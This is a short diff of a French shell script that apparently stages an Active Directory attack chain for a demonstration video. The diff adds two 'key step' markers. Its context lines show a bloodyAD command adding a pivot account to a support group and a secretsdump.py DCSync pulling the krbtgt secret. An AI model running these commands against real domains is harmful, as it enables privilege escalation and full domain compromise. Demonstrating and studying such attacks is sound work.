@@ -92,6 +92,7 @@ trace '12-saut1-ajout-groupe-support' \
         add groupMember "$GRP_SUPPORT" "$PIVOT_USER"
 CODE_SAUT1=$?
 
+ECRAN_CLE=1   # etape cle de la video : le premier saut, prouve
 trace '13-verification-membres-support' \
     bloodyAD --host "$DC_IP" -d "$DOMAINE_FQDN" \
         -u "$PIVOT_USER" -p "$PIVOT_PASS" \
@@ -209,6 +210,7 @@ log '--- Saut 4 : replication des secrets du domaine ---'
 log "Avec son PROPRE mot de passe -- present dans un dictionnaire public de"
 log "2009 -- $PIVOT_USER replique desormais les secrets du domaine."
 
+ECRAN_CLE=1   # etape cle de la video : le secret krbtgt
 trace '18-saut4-dcsync' \
     secretsdump.py -just-dc-user krbtgt \
         "$DOMAINE_FQDN/$PIVOT_USER:$PIVOT_PASS@$DC_IP"
